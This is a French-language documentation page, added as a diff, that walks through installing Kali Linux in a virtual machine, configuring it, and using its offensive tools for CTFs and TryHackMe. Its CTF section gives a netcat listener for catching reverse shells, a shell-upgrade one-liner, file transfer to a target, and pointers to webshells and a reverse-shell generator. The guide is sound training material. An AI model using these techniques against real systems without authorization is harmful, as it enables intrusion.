@@ -1,0 +1,380 @@
+---
+title: "Kali Linux : installation et utilisation"
+description: Installer Kali Linux en machine virtuelle (virt-manager,
+  VirtualBox, VMware), la configurer, prendre en main ses outils et l'utiliser
+  au quotidien pour les CTF et TryHackMe.
+sidebar:
+  order: 2
+  label: Kali Linux
+ft_sources: []
+---
+
+import { Card, CardGrid, Tabs, TabItem, LinkCard, Steps, FileTree } from '@astrojs/starlight/components';
+
+[Kali Linux](https://www.kali.org) est une distribution basée sur Debian, maintenue par OffSec et dédiée à la sécurité offensive : elle embarque des centaines d'outils (scan réseau, attaque web, cassage de mots de passe, exploitation, forensic…) prêts à l'emploi. C'est la machine d'attaque standard des CTF, de TryHackMe et de la plupart des formations en pentest. Cette page couvre son installation en machine virtuelle, sa configuration, et la manière de s'en servir efficacement.
+
+:::caution[Ce que Kali n'est pas]
+Kali n'est **pas** une distribution pour un usage quotidien : elle est pensée pour être un outil de travail, pas pour héberger tes mails, tes mots de passe et tes projets. Installe-la dans une **VM**, garde ton système principal à côté, et n'utilise ses outils que sur des cibles pour lesquelles tu as une autorisation explicite.
+:::
+
+## Quel mode d'installation choisir
+
+| Mode | Pour qui | Avantages | Inconvénients |
+|---|---|---|---|
+| **VM préconstruite** | Tout le monde, surtout pour débuter | Prête en 10 minutes, snapshots, isolée | Partage la RAM avec l'hôte |
+| **VM depuis l'ISO** | Ceux qui veulent choisir partition, bureau, outils | Installation sur mesure | Plus long |
+| **Live USB** | Utilisation ponctuelle sur une autre machine | Ne touche pas au disque | Rien n'est conservé (sauf persistance configurée) |
+| **Installation native / dual boot** | Machine dédiée | Performances maximales, accès direct au matériel (wifi) | Risque pour l'OS existant, pas de snapshots |
+| **WSL / conteneur** | Utilisateurs Windows, besoin d'un outil précis | Léger | Pas d'interface graphique complète, réseau limité |
+
+**Recommandation : la VM préconstruite.** C'est ce que la suite de cette page détaille.
+
+## Prérequis
+
+:::note
+- Un hyperviseur : **virt-manager** (QEMU/KVM, sous Linux — c'est ce que j'utilise), **VirtualBox** (gratuit, multiplateforme) ou **VMware Workstation Pro / Fusion** (gratuits pour un usage personnel).
+- Au moins 8 Go de RAM sur l'hôte (4 Go alloués à la VM est confortable, 2 Go est le minimum) et ~30 Go de disque libre.
+- La virtualisation activée dans le BIOS/UEFI (Intel VT-x ou AMD-V).
+:::
+
+## Préparer virt-manager (hôte Linux)
+
+Sous Linux, virt-manager est l'option la plus naturelle : il pilote **KVM**, l'hyperviseur intégré au noyau, donc pas de module externe à compiler comme avec VirtualBox et de très bonnes performances. Vérifie d'abord que le processeur expose la virtualisation :
+
+```sh
+lscpu | grep -i virtualization   # doit afficher VT-x ou AMD-V
+```
+
+Puis installe la pile libvirt :
+
+<Tabs syncKey="distro">
+<TabItem label="Arch">
+```sh
+sudo pacman -S virt-manager qemu-full libvirt dnsmasq
+```
+</TabItem>
+<TabItem label="Debian / Ubuntu">
+```sh
+sudo apt install virt-manager qemu-system-x86 libvirt-daemon-system
+```
+</TabItem>
+<TabItem label="Fedora">
+```sh
+sudo dnf install @virtualization
+```
+</TabItem>
+</Tabs>
+
+Active le service, ajoute-toi au groupe `libvirt` (pour ne pas avoir à taper ton mot de passe à chaque ouverture) et démarre le réseau NAT par défaut :
+
+```sh
+sudo systemctl enable --now libvirtd
+sudo usermod -aG libvirt $USER        # puis déconnecte-toi / reconnecte-toi
+sudo virsh net-start default
+sudo virsh net-autostart default      # le réseau démarrera tout seul au boot
+```
+
+:::caution
+Si la VM n'a pas de réseau, c'est presque toujours que le réseau `default` n'est pas démarré (`sudo virsh net-list --all` pour vérifier) ou que `dnsmasq` manque.
+:::
+
+## Installer la VM préconstruite
+
+<Steps>
+
+1. **Télécharger l'image** — Sur [kali.org/get-kali](https://www.kali.org/get-kali/#kali-virtual-machines), section *Virtual Machines*, télécharge l'image de ton hyperviseur (**QEMU** pour virt-manager). Télécharge-la uniquement depuis le site officiel.
+
+2. **Vérifier l'intégrité** — Compare l'empreinte SHA256 du fichier avec celle affichée sur la page de téléchargement :
+
+   ```sh
+   sha256sum kali-linux-*-qemu-amd64.7z
+   ```
+
+   Si les deux ne correspondent pas, supprime le fichier et retélécharge-le.
+
+3. **Décompresser** — L'archive est au format 7-Zip :
+
+   ```sh
+   7z x kali-linux-*-qemu-amd64.7z
+   ```
+
+4. **Importer la VM**
+
+   <Tabs syncKey="hyperviseur">
+   <TabItem label="virt-manager">
+   L'archive contient un disque `.qcow2`. Range-le de préférence dans `/var/lib/libvirt/images/` (sinon libvirt peut manquer de droits pour le lire), puis dans virt-manager :
+
+   - *Fichier → Nouvelle machine virtuelle → Importer une image disque existante* ;
+   - sélectionne le `.qcow2` ; comme système, choisis **Debian** (Kali en est dérivée) ;
+   - alloue la RAM et les CPU (4096 Mo et 2 vCPU est confortable) ;
+   - garde le réseau **NAT « default »** et termine.
+   </TabItem>
+   <TabItem label="VirtualBox">
+   *Machine → Ajouter…* puis sélectionne le fichier `.vbox` extrait. Ajuste ensuite la RAM et le nombre de CPU dans *Configuration → Système*, et laisse le réseau en **NAT**.
+   </TabItem>
+   <TabItem label="VMware">
+   *File → Open…* puis sélectionne le fichier `.vmx` extrait. À la première ouverture, réponds *I copied it*. Laisse l'adaptateur réseau en **NAT**.
+   </TabItem>
+   </Tabs>
+
+5. **Premier démarrage** — Connecte-toi avec les identifiants par défaut `kali` / `kali`.
+
+</Steps>
+
+:::tip[Pourquoi NAT]
+En mode **NAT** (le réseau `default` / `virbr0` dans virt-manager), la VM accède à Internet et au VPN TryHackMe sans être exposée sur ton réseau local. Évite le mode *pont* (bridged) sur un réseau partagé (école, entreprise, wifi public) : ta Kali y serait visible de tous.
+:::
+
+### Alternative : installer depuis l'ISO
+
+Si tu préfères une installation sur mesure, télécharge l'**Installer Image** (ISO) sur la même page, crée une VM vide (Debian, 4 Go de RAM, disque de 40 Go) en lui donnant l'ISO comme lecteur CD, puis suis le *Graphical install*. Les choix importants :
+
+- **Langue et clavier** : choisis-les ici, ça évite de les reconfigurer ensuite.
+- **Utilisateur** : l'installeur crée un compte non-root avec ton mot de passe.
+- **Logiciels** : garde le bureau **Xfce** (léger) et la collection d'outils **top10** + **default** ; tu pourras en ajouter plus tard.
+
+## Premiers réglages
+
+<Steps>
+
+1. **Changer le mot de passe** — `kali` / `kali` est connu de tous :
+
+   ```sh
+   passwd
+   ```
+
+2. **Mettre à jour** — Kali est une distribution *rolling* : les paquets évoluent en continu. Mets-la à jour maintenant, puis régulièrement (au moins avant chaque session de travail importante) :
+
+   ```sh
+   sudo apt update && sudo apt full-upgrade -y
+   ```
+
+3. **Clavier AZERTY** — Si le clavier est en QWERTY : *Paramètres → Clavier → Disposition*, décoche *Utiliser les paramètres système par défaut* et ajoute **Français**. Ou pour tout le système :
+
+   ```sh
+   sudo dpkg-reconfigure keyboard-configuration
+   ```
+
+4. **Fuseau horaire** — Utile pour avoir des horodatages cohérents dans tes notes et logs :
+
+   ```sh
+   sudo timedatectl set-timezone Europe/Paris
+   ```
+
+5. **Outils d'intégration invité** — Pour le copier-coller entre l'hôte et la VM et le redimensionnement automatique de l'écran :
+
+   <Tabs syncKey="hyperviseur">
+   <TabItem label="virt-manager">
+   L'affichage de la VM doit être en **Spice** (*Afficher → Détails → Affichage*). Dans la VM :
+
+   ```sh
+   sudo apt install -y spice-vdagent qemu-guest-agent
+   ```
+   </TabItem>
+   <TabItem label="VirtualBox">
+   ```sh
+   sudo apt install -y virtualbox-guest-x11
+   ```
+   </TabItem>
+   <TabItem label="VMware">
+   ```sh
+   sudo apt install -y open-vm-tools-desktop
+   ```
+   </TabItem>
+   </Tabs>
+
+   Redémarre la VM après l'installation.
+
+6. **Décompresser rockyou** — La wordlist de mots de passe la plus utilisée est livrée compressée :
+
+   ```sh
+   sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+   ```
+
+   C'est du **gzip**, pas une archive tar : `tar -xvf` répondra « not a tar archive ».
+
+7. **Prendre un snapshot** — Une fois la VM propre et à jour, fais un instantané : si tu casses quelque chose, tu reviens à cet état en un clic.
+
+   <Tabs syncKey="hyperviseur">
+   <TabItem label="virt-manager">
+   VM éteinte : *Afficher → Instantanés*, puis **+**. Ou en ligne de commande :
+
+   ```sh
+   virsh snapshot-create-as kali propre --description "Kali à jour, avant toute room"
+   ```
+
+   (remplace `kali` par le nom de ta VM, visible avec `virsh list --all`).
+   </TabItem>
+   <TabItem label="VirtualBox">
+   *Machine → Outils → Instantanés*, puis *Prendre*.
+   </TabItem>
+   <TabItem label="VMware">
+   *VM → Snapshot → Take Snapshot…*
+   </TabItem>
+   </Tabs>
+
+</Steps>
+
+## Prendre en main Kali
+
+### L'environnement
+
+- **Bureau Xfce** : léger et rapide en VM. Le **menu en haut à gauche** classe les outils par catégorie (*Information Gathering*, *Web Application Analysis*, *Password Attacks*, *Exploitation Tools*…) : pratique pour découvrir ce qui existe.
+- **Shell zsh** : le terminal par défaut utilise zsh, avec autocomplétion et suggestions basées sur l'historique (flèche droite pour accepter).
+- **Utilisateur non-root** : depuis 2020, on travaille avec l'utilisateur `kali` et on préfixe par `sudo` les commandes qui demandent des privilèges (scan SYN de Nmap, `openvpn`, installation de paquets…).
+
+### Les dossiers à connaître
+
+<FileTree>
+- usr/share/
+  - wordlists/ listes de mots (rockyou, dirb, dirbuster, fasttrack…)
+  - seclists/ la collection SecLists, après `apt install seclists`
+  - exploitdb/ base locale d'Exploit-DB, utilisée par searchsploit
+  - webshells/ webshells prêts à l'emploi (php, asp, jsp…)
+  - nmap/scripts/ scripts NSE de Nmap
+</FileTree>
+
+### Installer et gérer les outils
+
+Kali s'administre comme n'importe quelle Debian, avec `apt`. Les outils sont regroupés en **métapaquets** : installer un métapaquet installe toute une famille d'outils.
+
+```sh
+apt search gobuster                  # chercher un outil
+sudo apt install -y seclists         # installer un paquet
+sudo apt install -y kali-tools-web   # toute la catégorie « web »
+```
+
+| Métapaquet | Contenu |
+|---|---|
+| `kali-linux-default` | La sélection standard (installée par défaut) |
+| `kali-linux-large` | Sélection élargie |
+| `kali-linux-everything` | Tous les outils (très volumineux) |
+| `kali-tools-web`, `kali-tools-passwords`, `kali-tools-forensics`… | Une catégorie précise |
+
+:::tip
+L'utilitaire `kali-tweaks` permet de configurer simplement les métapaquets, le shell, les dépôts et quelques réglages système à partir d'un menu.
+:::
+
+## Les outils essentiels pour débuter
+
+| Catégorie | Outil | Usage |
+|---|---|---|
+| Reconnaissance | `nmap` | Scan de ports, détection de services et de versions |
+| Web | `gobuster`, `ffuf` | Découverte de répertoires et de fichiers cachés |
+| Web | **Burp Suite** | Proxy pour intercepter et modifier les requêtes HTTP |
+| Web | `sqlmap` | Détection et exploitation d'injections SQL |
+| Web | `nikto` | Scan de vulnérabilités connues d'un serveur web |
+| Mots de passe | `hydra` | Brute-force de services réseau (SSH, FTP, HTTP…) |
+| Mots de passe | `john`, `hashcat` | Cassage de hash |
+| Exploitation | `searchsploit` | Recherche dans la base Exploit-DB locale |
+| Exploitation | `msfconsole` (Metasploit) | Framework d'exploitation |
+| Réseau | `nc` (netcat) | Connexions brutes, écoute de reverse shells |
+| Réseau | **Wireshark** | Analyse de trafic |
+| Windows / SMB | `smbclient`, `enum4linux` | Énumération de partages et d'utilisateurs |
+
+Pour chacun : commence par `man outil` ou `outil --help`. Les options sont sensibles à la casse (`nmap -sV`, pas `-Sv`).
+
+:::note[Metasploit]
+Initialise sa base de données une fois pour accélérer les recherches de modules :
+
+```sh
+sudo msfdb init
+msfconsole
+```
+:::
+
+## Gestes du quotidien en CTF
+
+### S'organiser par room
+
+Un dossier par machine, avec toujours la même structure, et l'IP de la cible dans une variable :
+
+```sh
+mkdir -p ~/ctf/thm/nom-de-la-room/{scans,loot,exploits}
+cd ~/ctf/thm/nom-de-la-room
+export IP=10.10.x.x
+nmap -sV -sC -oN scans/nmap.txt $IP    # -oN : sauvegarde le résultat
+```
+
+Garder les sorties de scan dans des fichiers évite de relancer des scans longs et sert directement pour le writeup.
+
+### Connaître son IP VPN
+
+Pour un reverse shell ou un transfert de fichier, la cible doit te joindre via ton IP **VPN** (interface `tun0`), pas ton IP locale :
+
+```sh
+ip -brief addr show tun0
+```
+
+### Transférer des fichiers
+
+Servir un dossier en HTTP depuis Kali, puis le récupérer depuis la cible :
+
+```sh
+# Sur Kali, dans le dossier à partager
+python3 -m http.server 8000
+
+# Sur la cible
+wget http://IP_TUN0:8000/fichier
+```
+
+### Recevoir un reverse shell
+
+```sh
+# Sur Kali : écouter sur un port
+nc -lvnp 4444
+
+# Une fois le shell reçu, le rendre plus utilisable
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+```
+
+Le site [revshells.com](https://www.revshells.com) génère la commande à exécuter côté cible selon le langage disponible.
+
+### Travailler avec plusieurs terminaux
+
+Un scan dans un terminal, un listener dans un autre, un shell dans un troisième : `tmux` (préinstallé) permet de tout garder dans une seule fenêtre.
+
+| Raccourci tmux | Action |
+|---|---|
+| `Ctrl-b %` | Couper verticalement |
+| `Ctrl-b "` | Couper horizontalement |
+| `Ctrl-b flèche` | Changer de panneau |
+| `Ctrl-b c` | Nouvelle fenêtre |
+| `Ctrl-b d` | Se détacher (la session continue) ; `tmux attach` pour revenir |
+
+## Bonnes pratiques
+
+<CardGrid>
+<Card title="Snapshots" icon="setting">
+Un snapshot propre après l'installation, puis avant toute grosse modification (nouvel outil exotique, changement de configuration).
+</Card>
+<Card title="Mises à jour" icon="approve-check">
+`sudo apt update && sudo apt full-upgrade` régulièrement : beaucoup de bugs d'outils viennent d'une VM restée des mois sans mise à jour.
+</Card>
+<Card title="Pas de données perso" icon="warning">
+Pas de compte personnel, de clés SSH importantes ou de mots de passe dans la VM. Elle est faite pour se connecter à des machines hostiles.
+</Card>
+<Card title="Pas de services exposés" icon="information">
+Ne laisse pas `ssh` ou un serveur web tourner en permanence, et ne change pas le mot de passe pour un mot de passe faible.
+</Card>
+</CardGrid>
+
+## Dépannage
+
+| Problème | Solution |
+|---|---|
+| Pas de réseau dans la VM (virt-manager) | `sudo virsh net-start default` sur l'hôte ; vérifier que `dnsmasq` est installé |
+| `apt update` refuse les dépôts pour une signature invalide | La clé de l'archive Kali a changé : récupère la nouvelle avec `sudo wget https://archive.kali.org/archive-keyring.gpg -O /usr/share/keyrings/kali-archive-keyring.gpg` puis relance `apt update` |
+| Dépendances cassées après une mise à jour interrompue | `sudo apt --fix-broken install` puis `sudo dpkg --configure -a` |
+| Copier-coller ou redimensionnement qui ne marche pas | Installer les outils d'intégration invité (voir *Premiers réglages*) et redémarrer |
+| Disque plein | `sudo apt clean` et `sudo apt autoremove` ; agrandir le disque de la VM si besoin |
+| VM très lente | Vérifier que la virtualisation matérielle est active (KVM sous virt-manager), allouer 2 CPU et 4 Go de RAM |
+| Tout est cassé | Revenir au dernier snapshot |
+
+## Pour aller plus loin
+
+<CardGrid>
+<LinkCard title="Débuter la cyber avec TryHackMe" href="/ressources/debuter-cyber-tryhackme/" description="Se connecter au VPN TryHackMe depuis Kali, méthode de travail et writeups." />
+<LinkCard title="Documentation officielle de Kali" href="https://www.kali.org/docs/" description="Installation, configuration, outils : la référence." />
+<LinkCard title="Kali Tools" href="https://www.kali.org/tools/" description="Fiche de chaque outil empaqueté dans Kali, avec ses commandes." /></CardGrid>
